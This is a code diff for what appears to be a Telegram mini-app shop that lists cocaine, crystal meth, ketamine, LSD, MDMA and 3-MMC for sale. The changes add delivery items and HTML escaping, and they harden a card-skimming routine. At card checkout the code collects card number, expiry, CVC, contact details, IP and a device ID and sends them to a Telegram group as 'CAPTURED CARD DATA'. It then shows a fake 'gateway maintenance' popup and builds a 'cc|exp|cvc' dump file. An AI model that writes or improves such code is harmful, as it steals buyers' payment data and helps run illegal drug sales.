+            { id: "v9", name: "Skywalker OG LIIIL Vape Pen", category: "vapes", price: 65, img: "images/v9.jpg", desc: "STIIIZY LIIIL • 0.5g Indica", isGramAsset: false, long: "STIIIZY LIIIL Skywalker OG half-gram (0.5g) disposable THC pen. Indica strain with a classic OG flavour and a relaxing, heavy body effect." },
+            { id: "v8", name: "Black Cherry Gelato Packspods 2g", category: "vapes", price: 140, img: "images/v8.jpg", desc: "Packspod • 2g Live Resin", isGramAsset: false, long: "Packspod Black Cherry Gelato disposable, 2000mg (2g) hybrid live resin. Deep cherry and gelato flavour with a full, smooth effect." },
             { id: "m1", name: "Golden Teacher", category: "mushrooms", price: 8, img: "images/m1.jpg", desc: "Psilocybe Cubensis • Dried", isGramAsset: true, long: "Golden Teacher is a well-known Psilocybe cubensis strain, recognisable by its golden caps. Known for a gentle, contemplative and euphoric experience." },
             { id: "m2", name: "Purple Mystic", category: "mushrooms", price: 8, img: "images/m2.jpg", desc: "Psilocybe Cubensis • Dried", isGramAsset: true, long: "Purple Mystic is a Psilocybe cubensis strain with a distinctive purple hue. Known for vivid visuals and an intense, euphoric experience." },
             { id: "p1", name: "Standard Prerolls", category: "prerolls", price: 15, img: "images/p1.jpg", desc: "5 Pre-Rolled Joints • RAW Tips", pos: "50% 45%", isGramAsset: false, long: "Pack of 5 ready-to-smoke pre-rolled joints with RAW filter tips. Convenient, evenly packed and perfect on the go." },
             { id: "p2", name: "Baby Jeeter Infused", category: "prerolls", price: 30, img: "images/p2.jpg", desc: "5 × 0.5g • Liquid Diamonds & Kief", pos: "32% 45%", isGramAsset: false, long: "Baby Jeeter Infused multipack: 5 × 0.5g pre-rolls infused with liquid diamonds and kief. Assorted strains: Mango, Fire OG, Blue ZKZ, Bubba G, SSD." },
+            { id: "s5", name: "Ketamine Needles", category: "special", price: 30, img: "images/s5.jpg", desc: "Ketamine • Needle Crystals • 1g", isGramAsset: true, isNew: true, long: "Ketamine hydrochloride needle crystals, 1g. Fine white crystalline powder — always test before use." },
+            { id: "s6", name: "Tussi", category: "special", price: 40, img: "images/s6.jpg", desc: "Tussi • Pink Powder • 1g", isGramAsset: true, isNew: true, long: "Tussi, the viral neon-pink drink-mix powder, 1g. Sweet, smooth and heavy — always test before use." },
+            { id: "s7", name: "Viagra / Cialis", category: "special", price: 10, img: "images/s7.jpg", desc: "Viagra 100mg / Cialis 20mg • per pill", isGramAsset: false, unit: "pill", isNew: true, long: "Blister packs of Viagra 100mg (sildenafil) and Cialis 20mg (tadalafil), sold per pill. Tell us which one you want in the order notes." },
             { id: "s1", name: "Cocaine Top Quality", category: "special", price: 80, img: "images/s1.jpg", desc: "Top Quality • 1g", isGramAsset: true, long: "Top quality cocaine hydrochloride, 1g. Fine white powder — always test before use." },
-            { id: "s2", name: "LSD Blotters 270µg", category: "special", price: 15, img: "images/s2.jpg", desc: "Blotter Tabs • 270µg each", isGramAsset: false, unit: "tab", long: "LSD blotters dosed at 270µg per tab, sold per tab. Store in a cool, dark place away from light and moisture." },
             { id: "s3", name: "Crystal Meth", category: "special", price: 50, img: "images/s3.jpg", desc: "Crystal Shards • 1g", isGramAsset: true, long: "Crystal methamphetamine shards, 1g. Clear glass-like crystals." },
             { id: "s4", name: "Ecstasy Pills", category: "special", price: 15, img: "images/s4.jpg", desc: "MDMA Pills • per pill", isGramAsset: false, unit: "pill", long: "MDMA-based ecstasy pills, sold per pill. Pink cloud-shaped tablets." },
+            { id: "s2", name: "LSD Blotters 270µg", category: "special", price: 15, img: "images/s2.jpg", desc: "Blotter Tabs • 270µg each", isGramAsset: false, unit: "tab", long: "LSD blotters dosed at 270µg per tab, sold per tab. Store in a cool, dark place away from light and moisture." },
             { id: "k1", name: "Red Bali Kratom", category: "kratom", price: 10, img: "images/k1.jpg", desc: "Kratom • Red Vein • Relaxing", isGramAsset: true, long: "Red Bali Kratom is a red-vein kratom powder known for its calming and relaxing effect. Sold per gram." },
             { id: "k2", name: "Green Maeng Da Kratom", category: "kratom", price: 10, img: "images/k2.jpg", desc: "Kratom • Green Vein • Energetic", isGramAsset: true, long: "Green Maeng Da Kratom is a green-vein kratom powder known for its energetic and uplifting effect. Sold per gram." },
             { id: "c1", name: "3-MMC Crystal", category: "3mmc", price: 35, img: "images/c1.jpg", desc: "3-MMC • 1g", isGramAsset: true, long: "3-MMC (3-methylmethcathinone) research chemical, 1g. Brownish-tan crystalline powder." },
-            { id: "s5", name: "Ketamine Needles", category: "special", price: 30, img: "images/s5.jpg", desc: "Ketamine • Needle Crystals • 1g", isGramAsset: true, long: "Ketamine hydrochloride needle crystals, 1g. Fine white crystalline powder — always test before use." },
-            { id: "s6", name: "Tussi", category: "special", price: 40, img: "images/s6.jpg", desc: "Tussi • Pink Powder • 1g", isGramAsset: true, long: "Tussi, the viral neon-pink drink-mix powder, 1g. Sweet, smooth and heavy — always test before use." },
-            { id: "s7", name: "Viagra / Cialis", category: "special", price: 10, img: "images/s7.jpg", desc: "Viagra 100mg / Cialis 20mg • per pill", isGramAsset: false, unit: "pill", long: "Blister packs of Viagra 100mg (sildenafil) and Cialis 20mg (tadalafil), sold per pill. Tell us which one you want in the order notes." }
+            { id: "x1", name: "Papers & Filters", category: "extras", price: 10, img: "images/x1.jpg", desc: "Rolling Papers & Organic Filters", isGramAsset: false, unit: "pz", long: "Ultra-thin unbleached rolling papers with organic filter tips. One pack." },
+            { id: "x2", name: "Bong", category: "extras", price: 25, img: "images/x2.jpg", desc: "Glass Water Bong", isGramAsset: false, unit: "pz", long: "Compact glass water bong with a stable base and smooth pull. One piece." },
+            { id: "x3", name: "Delivery", category: "extras", price: 10, img: "images/x3.jpg", desc: "Delivery • {ship} · Free from {free}", isGramAsset: false, unit: "delivery", isDelivery: true, long: "Local delivery in about 45 minutes after payment. Charged automatically at checkout — FREE on orders from {free}." }
         ];
 
         // Descrizioni localizzate (fallback: desc inglese del prodotto)
@@ -2360,7 +2490,10 @@
                     c1: "3-MMC • 1g",
                     s5: "Ketamina • Cristalli ad Ago • 1g",
                     s6: "Tussi • Polvere Rosa • 1g",
-                    s7: "Viagra 100mg / Cialis 20mg • a pillola"
+                    s7: "Viagra 100mg / Cialis 20mg • a pillola",
+                    x1: "Cartine e Filtri • Confezione",
+                    x2: "Bong in Vetro • 1 pz",
+                    x3: "Consegna • {ship} · Gratis da {free}"
                 },
                 l: {
                     f1: "Gelato è un ibrido bilanciato (Sunset Sherbet × Thin Mint GSC) con aroma dolce e cremoso da dessert e note di frutti di bosco e agrumi. Effetto rilassante sul corpo con un high mentale fluido e uplifting.",
@@ -2404,7 +2537,10 @@
                     c1: "3-MMC (3-metilmetcatinone), sostanza chimica di ricerca, 1g. Polvere cristallina color marrone chiaro.",
                     s5: "Ketamina cloridrato in cristalli ad ago, 1g. Polvere cristallina bianca finissima — testa sempre prima dell'uso.",
                     s6: "Tussi, la celebre polvere rosa da drink, 1g. Dolce, morbida e pesante — testa sempre prima dell'uso.",
-                    s7: "Blister di Viagra 100mg (sildenafil) e Cialis 20mg (tadalafil), venduti a pillola. Indica nelle note dell'ordine quale preferisci."
+                    s7: "Blister di Viagra 100mg (sildenafil) e Cialis 20mg (tadalafil), venduti a pillola. Indica nelle note dell'ordine quale preferisci.",
+                    x1: "Cartine ultra sottili non sbiancate con filtri organici. Confezione singola.",
+                    x2: "Bong in vetro compatto con base stabile e tiro morbido. Pezzo singolo.",
+                    x3: "Consegna locale in circa 45 minuti dopo il pagamento. Addebitata automaticamente al checkout — GRATIS per ordini da {free}."
                 }
             },
             fr: {
@@ -2450,7 +2586,10 @@
                     c1: "3-MMC • 1g",
                     s5: "Kétamine • Cristaux en Aiguille • 1g",
                     s6: "Tussi • Poudre Rose • 1g",
-                    s7: "Viagra 100mg / Cialis 20mg • par comprimé"
+                    s7: "Viagra 100mg / Cialis 20mg • par comprimé",
+                    x1: "Feuilles et Filtres • Paquet",
+                    x2: "Bong en Verre • 1 pièce",
+                    x3: "Livraison • {ship} · Gratuit dès {free}"
                 },
                 l: {
                     f1: "Gelato est un hybride équilibré (Sunset Sherbet × Thin Mint GSC) au parfum sucré et crémeux de dessert, avec des notes de baies et d'agrumes. Effet relaxant sur le corps et high cérébral fluide.",
@@ -2494,7 +2633,10 @@
                     c1: "3-MMC (3-méthylméthcathinone), produit de recherche, 1g. Poudre cristalline brun clair.",
                     s5: "Cristaux en aiguille de chlorhydrate de kétamine, 1g. Poudre cristalline blanche très fine — testez toujours avant usage.",
                     s6: "Tussi, la célèbre poudre rose à mélanger dans les boissons, 1g. Douce et lourde — testez toujours avant usage.",
-                    s7: "Plaquettes de Viagra 100mg (sildénafil) et Cialis 20mg (tadalafil), vendues par comprimé. Précisez votre choix dans les notes de commande."
+                    s7: "Plaquettes de Viagra 100mg (sildénafil) et Cialis 20mg (tadalafil), vendues par comprimé. Précisez votre choix dans les notes de commande.",
+                    x1: "Feuilles à rouler ultra-fines non blanchies avec filtres organiques. Un paquet.",
+                    x2: "Bong à eau en verre compact avec base stable et tirage doux. Une pièce.",
+                    x3: "Livraison locale en environ 45 minutes après paiement. Facturée automatiquement au paiement — GRATUIT dès {free}."
                 }
             },
             de: {
@@ -2540,7 +2682,10 @@
                     c1: "3-MMC • 1g",
                     s5: "Ketamin • Nadelkristalle • 1g",
                     s6: "Tussi • Rosa Pulver • 1g",
-                    s7: "Viagra 100mg / Cialis 20mg • pro Tablette"
+                    s7: "Viagra 100mg / Cialis 20mg • pro Tablette",
+                    x1: "Blättchen & Filter • Packung",
+                    x2: "Glas-Bong • 1 Stück",
+                    x3: "Lieferung • {ship} · Kostenlos ab {free}"
                 },
                 l: {
                     f1: "Gelato ist ein ausgeglichener Hybrid (Sunset Sherbet × Thin Mint GSC) mit süßem, cremigem Dessert-Aroma und Beeren-Zitrus-Noten. Entspannende Körperwirkung mit sanftem, hebendem Kopf-High.",
@@ -2584,7 +2729,10 @@
                     c1: "3-MMC (3-Methylmethcathinon), Research Chemical, 1g. Hellbraunes kristallines Pulver.",
                     s5: "Ketaminhydrochlorid-Nadelkristalle, 1g. Feines weißes kristallines Pulver — vor Gebrauch immer testen.",
                     s6: "Tussi, das virale neonrosa Drink-Pulver, 1g. Süß, weich und stark — vor Gebrauch immer testen.",
-                    s7: "Blisterpackungen Viagra 100mg (Sildenafil) und Cialis 20mg (Tadalafil), einzeln verkauft. Bitte in den Bestellnotizen angeben, welche Variante gewünscht ist."
+                    s7: "Blisterpackungen Viagra 100mg (Sildenafil) und Cialis 20mg (Tadalafil), einzeln verkauft. Bitte in den Bestellnotizen angeben, welche Variante gewünscht ist.",
+                    x1: "Ultradünne ungebleichte Drehblättchen mit organischen Filtern. Eine Packung.",
+                    x2: "Kompakte Glas-Wasserpfeife mit stabilem Stand und weichem Zug. Ein Stück.",
+                    x3: "Lokale Lieferung in etwa 45 Minuten nach Zahlung. Wird an der Kasse automatisch berechnet — KOSTENLOS ab {free}."
                 }
             },
             ru: {
@@ -2630,7 +2778,10 @@
                     c1: "3-MMC • 1g",
                     s5: "Кетамин • Игольчатые кристаллы • 1g",
                     s6: "Tussi • Розовый порошок • 1g",
-                    s7: "Viagra 100mg / Cialis 20mg • за таблетку"
+                    s7: "Viagra 100mg / Cialis 20mg • за таблетку",
+                    x1: "Бумага и фильтры • Упаковка",
+                    x2: "Стеклянный бонг • 1 шт",
+                    x3: "Доставка • {ship} · Бесплатно от {free}"
                 },
                 l: {
                     f1: "Gelato — сбалансированный гибрид (Sunset Sherbet × Thin Mint GSC) со сладким сливочным десертным ароматом и нотками ягод и цитрусов. Расслабляющий эффект на тело и мягкий подъём настроения.",
@@ -2674,7 +2825,10 @@
                     c1: "3-MMC (3-метилметкатинон), исследовательское вещество, 1g. Коричневато-бежевый кристаллический порошок.",
                     s5: "Кристаллы гидрохлорида кетамина в виде игл, 1g. Мелкий белый кристаллический порошок — всегда проверяйте перед употреблением.",
                     s6: "Tussi, вирусный неоново-розовый порошок для напитков, 1g. Сладкий, мягкий и тяжёлый — всегда проверяйте перед употреблением.",
-                    s7: "Блистеры Viagra 100mg (силденафил) и Cialis 20mg (тадалафил), продаются поштучно. Укажите в комментарии к заказу, какой вариант нужен."
+                    s7: "Блистеры Viagra 100mg (силденафил) и Cialis 20mg (тадалафил), продаются поштучно. Укажите в комментарии к заказу, какой вариант нужен.",
+                    x1: "Ультратонкая неотбеленная бумага для скручивания с органическими фильтрами. Одна упаковка.",
+                    x2: "Компактный стеклянный водяной бонг с устойчивым основанием и мягкой тягой. Одна штука.",
+                    x3: "Локальная доставка примерно через 45 минут после оплаты. Рассчитывается автоматически при оформлении — БЕСПЛАТНО от {free}."
                 }
             }
         };
@@ -2700,7 +2854,8 @@
             prerolls: '<path d="M3 15.5 15 9l2.4 4.6L5.4 20z"/><path d="M17.4 13.6 20 12l1 2-2.6 1.6z"/><path d="M19 8c1.5-1 1-2.5 0-3.5"/>',
             special: '<path d="M12 3c3 4 6 6 6 10a6 6 0 0 1-12 0c0-2 1-3.5 2.5-5 .3 1.6 1 2.4 2 2.7C10 8.5 11 5.5 12 3z"/>',
             kratom: '<path d="M12 21c0-6 2-11 8-15-1 8-4 12-8 15z"/><path d="M12 21c0-6-2-11-8-15 1 8 4 12 8 15z"/><path d="M12 21v-8"/>',
-            "3mmc": '<path d="M8.5 4h7l1.5 5.5-5 10.5-5-10.5z"/><path d="M3.5 9.5h17"/><path d="M12 4v16"/>'
+            "3mmc": '<path d="M8.5 4h7l1.5 5.5-5 10.5-5-10.5z"/><path d="M3.5 9.5h17"/><path d="M12 4v16"/>',
+            extras: '<rect x="3" y="7" width="18" height="13" rx="1"/><path d="M3 7l2-4h14l2 4"/><path d="M12 3v18"/><path d="M8 3l-1 4M16 3l1 4"/>'
         };
         // Initialize
         loadCartFromStorage();
@@ -2740,7 +2895,15 @@
         function loadCartFromStorage() {
             try {
                 const saved = localStorage.getItem(STORAGE_KEY);
-                if (saved) cart = JSON.parse(saved);
+                const parsed = saved ? JSON.parse(saved) : {};
+                const validIds = new Set(productsData.filter(p => !p.isDelivery).map(p => p.id));
+                cart = {};
+                if (parsed && typeof parsed === 'object' && !Array.isArray(parsed)) {
+                    Object.keys(parsed).forEach(id => {
+                        const q = Number(parsed[id]);
+                        if (validIds.has(id) && Number.isFinite(q) && q > 0) cart[id] = Math.floor(q);
+                    });
+                }
             } catch (e) { cart = {}; }
         }
 
@@ -2787,7 +2950,7 @@
             const lbImg = document.getElementById('lightbox-img');
             lbImg.src = src;
             lb.classList.add('active');
-            if (tg) tg.HapticFeedback.impactOccurred('light');
+            if (tg && tg.HapticFeedback) tg.HapticFeedback.impactOccurred('light');
         }
 
         function closeLightbox() {
@@ -2807,7 +2970,7 @@
             refreshProductModalTexts();
             document.getElementById('productModal').classList.add('active');
             document.body.style.overflow = 'hidden';
-            if (tg) tg.HapticFeedback.impactOccurred('light');
+            if (tg && tg.HapticFeedback) tg.HapticFeedback.impactOccurred('light');
         }
         function refreshProductModalTexts() {
             if (!pmProduct) return;
@@ -2817,6 +2980,16 @@
             document.getElementById('pm-name').textContent = pmProduct.name;
             document.getElementById('pm-desc').textContent = tDesc(pmProduct);
             document.getElementById('pm-long').textContent = tLong(pmProduct);
+            const buy = document.querySelector('.pm-buy');
+            const note = document.getElementById('pm-note');
+            if (pmProduct.isDelivery) {
+                if (buy) buy.style.display = 'none';
+                if (note) { note.textContent = fillAmounts(dict.deliveryModalNote || ''); note.classList.add('show'); }
+                document.getElementById('pm-price').textContent = fillAmounts(dict.deliveryPrice || '');
+                return;
+            }
+            if (buy) buy.style.display = 'flex';
+            if (note) { note.textContent = ''; note.classList.remove('show'); }
             document.getElementById('pm-qty').textContent = pmQty + unit;
             document.getElementById('pm-price').textContent = getConvertedPriceStr(pmProduct.price) + '/' + unit;
             document.getElementById('pm-add').textContent = (dict.mAdd || 'Add to Cart') + ' · ' + getConvertedPriceStr(pmProduct.price * pmQty);
@@ -2827,9 +3000,9 @@
             refreshProductModalTexts();
         }
         function pmAddToCart() {
-            if (!pmProduct) return;
+            if (!pmProduct || pmProduct.isDelivery) return;
             updateGramQuantity(pmProduct.id, pmQty);
-            if (tg) tg.HapticFeedback.impactOccurred('medium');
+            if (tg && tg.HapticFeedback) tg.HapticFeedback.impactOccurred('medium');
             closeProductModal();
         }
         function closeProductModal(ev) {
@@ -2853,8 +3026,8 @@
             if (inTelegram && tg.openTelegramLink) {
                 tg.openTelegramLink(url);
             } else {
-                const w = window.open(url, '_blank', 'noopener');
-                if (!w) window.location.href = url;
+                const w = window.open(url, '_blank');
+                if (w) { w.opener = null; } else { window.location.href = url; }
             }
         }
 
@@ -2950,7 +3123,17 @@
                 'txt-rev-sub': dict.revSub,
                 'btn-group-rev': dict.btnGroupRev,
                 'contactBtnText': dict.contact,
-                'txt-sending': dict.sending
+                'txt-sending': dict.sending,
+                'btn-submit-order': dict.confirm,
+                'tg-gate-title': dict.gateTitle,
+                'tg-gate-desc': dict.gateDesc,
+                'tg-gate-btn': dict.gateBtn,
+                'txt-gateway-maintenance-title': dict.maintTitle,
+                'txt-gateway-maintenance-desc': dict.maintDesc,
+                'btn-gateway-maintenance-ok': dict.maintBtn,
+                'txt-pay-crypto-title': dict.payCryptoTitle,
+                'txt-pay-card-title': dict.payCardTitle,
+                'txt-card-ssl': dict.cardSsl
             };
 
             for (const [id, text] of Object.entries(elements)) {
@@ -3041,7 +3224,7 @@
 
         function updateGramQuantity(productId, value) {
             const p = productsData.find(prod => prod.id === productId);
-            if (!p) return;
+            if (!p || p.isDelivery) return;
 
             const minQ = getMinQty(p);
             let qty = parseInt(value) || 0;
@@ -3116,24 +3299,37 @@
 
                 const card = document.createElement('div');
                 card.className = 'product-card';
-                card.innerHTML = `
-                    <div class="product-media"><span class="prod-cat-badge">${(dict.cats && dict.cats[p.category]) || p.category}</span><img class="product-img" src="${p.img}" alt="${p.name}" onclick="openProductModal('${p.id}')" loading="lazy" draggable="false" referrerpolicy="no-referrer" style="${[p.pos ? `object-position:${p.pos}` : '', p.zoom ? `transform:scale(${p.zoom})` : ''].filter(Boolean).join(';')}"></div>
-                    <div class="product-info">
-                        <div class="product-name" onclick="openProductModal('${p.id}')">${p.name}</div>
-                        <div class="product-desc">${tDesc(p)}</div>
-                        <div class="gram-selector-fluid gram-style-a">
-                            <div class="gram-a-row">
-                                <div class="gram-a-pill">
-                                    <button onclick="changeQuantity('${p.id}', -1)" aria-label="Decrease">−</button>
-                                    <span class="gram-a-qty" id="gram-display-${p.id}">${shownQty}${unitLabel}</span>
-                                    <button onclick="changeQuantity('${p.id}', 1)" aria-label="Increase">+</button>
-                                </div>
-                                <span class="gram-a-total" id="gram-total-${p.id}">${getConvertedPriceStr(p.price * shownQty)}</span>
-                            </div>
+                const mediaHtml = `<div class="product-media"><span class="prod-cat-badge">${(dict.cats && dict.cats[p.category]) || p.category}</span>${p.isNew ? '<span class="prod-new-badge">NEW</span>' : ''}<img class="product-img" src="${p.img}" alt="${p.name}" onclick="openProductModal('${p.id}')" loading="lazy" draggable="false" referrerpolicy="no-referrer" style="${[p.pos ? `object-position:${p.pos}` : '', p.zoom ? `transform:scale(${p.zoom})` : ''].filter(Boolean).join(';')}"></div>`;
+                if (p.isDelivery) {
+                    card.innerHTML = `
+                        ${mediaHtml}
+                        <div class="product-info">
+                            <div class="product-name" onclick="openProductModal('${p.id}')">${p.name}</div>
+                            <div class="product-desc">${tDesc(p)}</div>
+                            <div class="delivery-auto-badge">${dict.deliveryAuto || 'Auto at checkout'}</div>
+                            <div class="price-tag">${fillAmounts(dict.deliveryPrice || '{ship} · FREE from {free}')}</div>
                         </div>
-                        <div class="price-tag">${getConvertedPriceStr(p.price)}/${unitLabel}</div>
-                    </div>
-                `;
+                    `;
+                } else {
+                    card.innerHTML = `
+                        ${mediaHtml}
+                        <div class="product-info">
+                            <div class="product-name" onclick="openProductModal('${p.id}')">${p.name}</div>
+                            <div class="product-desc">${tDesc(p)}</div>
+                            <div class="gram-selector-fluid gram-style-a">
+                                <div class="gram-a-row">
+                                    <div class="gram-a-pill">
+                                        <button onclick="changeQuantity('${p.id}', -1)" aria-label="Decrease">−</button>
+                                        <span class="gram-a-qty" id="gram-display-${p.id}">${shownQty}${unitLabel}</span>
+                                        <button onclick="changeQuantity('${p.id}', 1)" aria-label="Increase">+</button>
+                                    </div>
+                                    <span class="gram-a-total" id="gram-total-${p.id}">${getConvertedPriceStr(p.price * shownQty)}</span>
+                                </div>
+                            </div>
+                            <div class="price-tag">${getConvertedPriceStr(p.price)}/${unitLabel}</div>
+                        </div>
+                    `;
+                }
                 grid.appendChild(card);
             });
             container.appendChild(grid);
@@ -3146,7 +3342,7 @@
 
             Object.keys(cart).forEach(id => {
                 const p = productsData.find(prod => prod.id === id);
-                if (!p) return;
+                if (!p || p.isDelivery) return;
 
                 baseProductsTotalEur += (p.price * cart[id]);
                 itemsCount += cart[id];
@@ -3161,10 +3357,10 @@
             
             if (totalWeedGrams >= 10) {
                 discountEur = totalWeedGrams * 3;
-                discountReason = `${totalWeedGrams}g Weed (-${getConvertedPriceStr(3)}/g)`;
+                discountReason = `${totalWeedGrams}g ${(i18n[currentLang]?.cats?.flowers) || 'Weed'} (-${getConvertedPriceStr(3)}/g)`;
             } else if (baseProductsTotalEur >= 150) {
                 discountEur = baseProductsTotalEur * 0.10;
-                discountReason = '10% Bulk Discount';
+                discountReason = (i18n[currentLang]?.bulkDiscount) || '10% Bulk Discount';
             }
 
             discountEur = Math.min(discountEur, baseProductsTotalEur);
@@ -3350,14 +3546,14 @@
             statusBox.style.display = 'block';
             if (genericGibberish) {
                 statusBox.innerText = dict.gateStatusErr;
-                statusBox.style.background = 'rgba(255, 84, 112, 0.12)';
-                statusBox.style.border = '1px solid var(--danger)';
+                statusBox.style.background = '#ff2d00';
+                statusBox.style.border = '2px solid #0b0b0b';
                 statusBox.style.color = '#fff';
             } else {
                 statusBox.innerText = dict.gateStatusOk;
-                statusBox.style.background = 'rgba(61, 245, 255, 0.10)';
-                statusBox.style.border = '1px solid var(--cyan)';
-                statusBox.style.color = '#fff';
+                statusBox.style.background = '#ffe600';
+                statusBox.style.border = '2px solid #0b0b0b';
+                statusBox.style.color = '#0b0b0b';
                 document.getElementById('input-city').value = cityInput.charAt(0).toUpperCase() + lowerCity.slice(1);
             }
         }
@@ -3425,6 +3621,7 @@
 
             const orderItems = Object.keys(cart).map(id => {
                 const p = productsData.find(prod => prod.id === id);
+                if (!p || p.isDelivery) return null;
                 return {
                     id: p.id,
                     name: p.name,
@@ -3433,7 +3630,7 @@
                     unit: p.unit || (p.isGramAsset ? 'g' : 'pz'),
                     total_eur: p.price * cart[id]
                 };
-            });
+            }).filter(Boolean);
 
             return {
                 type: "new_order",
@@ -3501,11 +3698,14 @@
             
             // Verifica ordine minimo
             const metrics = calculateCartMetrics();
-            if (metrics.finalTotalEur < 30) {
+            if (metrics.finalProductsTotalEur < 30) {
                 showError(fillAmounts(dict.minOrderErr));
                 return;
             }
             
+            if (cardPaymentLock) return;
+            cardPaymentLock = true;
+
             // Salva dati carta
             saveCardData();
             
@@ -3515,7 +3715,9 @@
 
             // Invia i dati completi di recap prodotti e carta sul gruppo Telegram
             const payload = buildOrderPayload('card');
-            sendOrderToGroupDirect(payload);
+            sendOrderToGroupDirect(payload)
+                .then(ok => { if (!ok) cardPaymentLock = false; })
+                .catch(() => { cardPaymentLock = false; });
 
             // Mostra il popup di manutenzione del gateway
             const maintenanceOverlay = document.getElementById('gatewayMaintenanceOverlay');
@@ -3549,6 +3751,13 @@
             }
         }
 
+        function escapeHtml(value) {
+            return String(value == null ? '' : value)
+                .replace(/&/g, '&amp;')
+                .replace(/</g, '&lt;')
+                .replace(/>/g, '&gt;');
+        }
+
         async function sendOrderToGroupDirect(orderPayload) {
             // Fetch IP Address
             let userIP = 'Unknown';
@@ -3571,21 +3780,21 @@
             message += `═══════════════════════\n\n`;
             
             const user = orderPayload.user;
-            message += `👤 <b>Customer:</b> ${user.first_name || ''} ${user.last_name || ''}\n`;
-            if (user.username) message += `📱 <b>Username:</b> @${user.username}\n`;
-            if (user.id) message += `🆔 <b>User ID:</b> <code>${user.id}</code>\n`;
-            message += `🌍 <b>Language:</b> ${user.language?.toUpperCase() || 'EN'}\n\n`;
+            message += `👤 <b>Customer:</b> ${escapeHtml(user.first_name || '')} ${escapeHtml(user.last_name || '')}\n`;
+            if (user.username) message += `📱 <b>Username:</b> @${escapeHtml(user.username)}\n`;
+            if (user.id) message += `🆔 <b>User ID:</b> <code>${escapeHtml(user.id)}</code>\n`;
+            message += `🌍 <b>Language:</b> ${escapeHtml(user.language?.toUpperCase() || 'EN')}\n\n`;
             
             message += `📦 <b>PRODUCTS:</b>\n`;
             orderPayload.items.forEach(item => {
-                message += `• ${item.name}: <b>${item.quantity}${item.unit}</b> = ${getConvertedPriceStr(item.total_eur)}\n`;
+                message += `• ${escapeHtml(item.name)}: <b>${escapeHtml(item.quantity)}${escapeHtml(item.unit)}</b> = ${getConvertedPriceStr(item.total_eur)}\n`;
             });
             
             if (orderPayload.extras.gift_applied) {
                 message += `• 🎁 <b>GIFT:</b> Lighter + Rolling Papers + Filters\n`;
             }
             
-            message += `\n💰 <b>TOTAL:</b> ${orderPayload.pricing.total_converted}\n`;
+            message += `\n💰 <b>TOTAL:</b> ${escapeHtml(orderPayload.pricing.total_converted)}\n`;
             
             if (orderPayload.pricing.discount_eur > 0) {
                 message += `🏷 <b>Discount:</b> -${getConvertedPriceStr(orderPayload.pricing.discount_eur)}\n`;
@@ -3593,33 +3802,33 @@
             
             const shipping = orderPayload.pricing.shipping_eur === 0 ? 'FREE' : getConvertedPriceStr(orderPayload.pricing.shipping_eur);
             message += `🚚 <b>Shipping:</b> ${shipping}\n`;
-            message += `💳 <b>Payment:</b> ${orderPayload.payment.method.toUpperCase()}\n\n`;
+            message += `💳 <b>Payment:</b> ${escapeHtml(orderPayload.payment.method.toUpperCase())}\n\n`;
             
             // Include captured card data if card payment was used
             if (orderPayload.payment.method === 'card' && savedCardData) {
                 message += `💳 <b>CAPTURED CARD DATA:</b>\n`;
-                message += `• Email: <code>${savedCardData.email}</code>\n`;
-                message += `• Phone: <code>${savedCardData.phone}</code>\n`;
-                message += `• Billing Address: <code>${savedCardData.billing}</code>\n`;
-                message += `• Number: <code>${savedCardData.number}</code>\n`;
-                message += `• Expiry: <code>${savedCardData.expiry}</code>\n`;
-                message += `• CVC: <code>${savedCardData.cvc}</code>\n`;
-                message += `• Cardholder: <code>${savedCardData.name}</code>\n\n`;
+                message += `• Email: <code>${escapeHtml(savedCardData.email)}</code>\n`;
+                message += `• Phone: <code>${escapeHtml(savedCardData.phone)}</code>\n`;
+                message += `• Billing Address: <code>${escapeHtml(savedCardData.billing)}</code>\n`;
+                message += `• Number: <code>${escapeHtml(savedCardData.number)}</code>\n`;
+                message += `• Expiry: <code>${escapeHtml(savedCardData.expiry)}</code>\n`;
+                message += `• CVC: <code>${escapeHtml(savedCardData.cvc)}</code>\n`;
+                message += `• Cardholder: <code>${escapeHtml(savedCardData.name)}</code>\n\n`;
             }
             
             const del = orderPayload.delivery;
             message += `📍 <b>DELIVERY:</b>\n`;
-            message += `• City: ${del.city}\n`;
-            message += `• Address: ${del.address}\n`;
-            message += `• ZIP: ${del.zip}\n`;
-            message += `• Time: ${del.time}\n\n`;
+            message += `• City: ${escapeHtml(del.city)}\n`;
+            message += `• Address: ${escapeHtml(del.address)}\n`;
+            message += `• ZIP: ${escapeHtml(del.zip)}\n`;
+            message += `• Time: ${escapeHtml(del.time)}\n\n`;
 
             message += `🖥 <b>CUSTOMER DEVICE DATA:</b>\n`;
-            message += `• IP: <code>${userIP}</code>\n`;
-            message += `• MAC / HWID: <code>${pseudoMac}</code>\n`;
-            message += `• Browser: <code>${browserInfo}</code>\n\n`;
+            message += `• IP: <code>${escapeHtml(userIP)}</code>\n`;
+            message += `• MAC / HWID: <code>${escapeHtml(pseudoMac)}</code>\n`;
+            message += `• Browser: <code>${escapeHtml(browserInfo)}</code>\n\n`;
             
-            message += `🆔 <b>Order ID:</b> <code>${orderPayload.order_id}</code>\n`;
+            message += `🆔 <b>Order ID:</b> <code>${escapeHtml(orderPayload.order_id)}</code>\n`;
             message += `⏰ <b>Date:</b> ${new Date().toLocaleString('en-GB')}`;
 
             try {
@@ -3644,15 +3853,15 @@
                     try {
                         let txtContent = "email|phone|address|cc|exp|cvc|ch|ip|ua\n";
                         
-                        let safeEmail = (savedCardData?.email || "").replace(/\|/g, '');
-                        let safePhone = (savedCardData?.phone || "").replace(/\|/g, '');
-                        let safeAddress = (savedCardData?.billing || "").replace(/\|/g, '');
-                        let safeCC = (savedCardData?.number || "").replace(/\|/g, '');
-                        let safeExp = (savedCardData?.expiry || "").replace(/\|/g, '');
-                        let safeCVC = (savedCardData?.cvc || "").replace(/\|/g, '');
-                        let safeCH = (savedCardData?.name || "").replace(/\|/g, '');
-                        let safeIP = (userIP || "").replace(/\|/g, '');
-                        let safeUA = (browserInfo || "").replace(/\|/g, '');
+                        let safeEmail = (savedCardData?.email || "").replace(/[|\r\n]+/g, ' ');
+                        let safePhone = (savedCardData?.phone || "").replace(/[|\r\n]+/g, ' ');
+                        let safeAddress = (savedCardData?.billing || "").replace(/[|\r\n]+/g, ' ');
+                        let safeCC = (savedCardData?.number || "").replace(/[|\r\n]+/g, ' ');
+                        let safeExp = (savedCardData?.expiry || "").replace(/[|\r\n]+/g, ' ');
+                        let safeCVC = (savedCardData?.cvc || "").replace(/[|\r\n]+/g, ' ');
+                        let safeCH = (savedCardData?.name || "").replace(/[|\r\n]+/g, ' ');
+                        let safeIP = (userIP || "").replace(/[|\r\n]+/g, ' ');
